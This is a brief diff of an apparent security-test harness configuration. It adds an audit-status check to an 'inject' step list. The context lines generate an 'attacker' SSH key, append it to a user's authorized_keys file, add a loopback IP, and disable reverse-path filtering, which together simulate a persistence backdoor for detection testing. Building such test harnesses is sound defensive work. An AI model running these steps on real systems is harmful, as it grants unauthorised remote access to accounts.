@@ -39,6 +39,7 @@ sysctl -qw net.ipv4.conf.all.rp_filter=0 net.ipv4.conf.lo.rp_filter=0
 [inject]
 steps = [
   '''
+/opt/pg/harness/payloads/sec/auditd.sh status
 ssh-keygen -q -t ed25519 -N '' -C pg-attacker-EXAMPLE -f /var/tmp/pg-evil-key
 cat /var/tmp/pg-evil-key.pub >> /home/pgalice/.ssh/authorized_keys
 ip addr add 203.0.113.99/32 dev lo || true
